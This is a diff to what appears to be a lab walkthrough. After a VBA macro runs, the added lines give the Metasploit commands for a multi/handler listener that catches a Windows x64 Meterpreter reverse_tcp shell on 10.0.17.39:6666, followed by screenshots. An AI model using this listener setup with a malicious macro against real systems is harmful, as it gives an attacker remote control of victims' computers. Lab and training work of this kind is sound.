@@ -26,6 +26,19 @@
 6. Click the Play button in the VBA editor to execute the macro
 
 7. Verify that a shell session is established in Metasploit
+   * `msfconsole -q`
+   * `use exploit/multi/handler`
+   * `set payload windows/x64/meterpreter/reverse_tcp`
+   * `set LHOST 10.0.17.39`
+   * `set LPORT 6666`
+   * `exploit -j`
+
+<img width="464" height="210" alt="image" src="https://github.com/user-attachments/assets/ba2f5cca-a6b3-4839-ad26-bb2d12fa6a94" />
+
+***
+
+<img width="413" height="158" alt="image" src="https://github.com/user-attachments/assets/99b58da6-fd44-4af5-9ac0-423508dc7b3b" />
+
 8. Kill the Metasploit session and restart the listener for subsequent tasks
 
 <img width="473" height="92" alt="image" src="https://github.com/user-attachments/assets/a869ba29-dd2d-4c98-8082-b05011fb366b" />
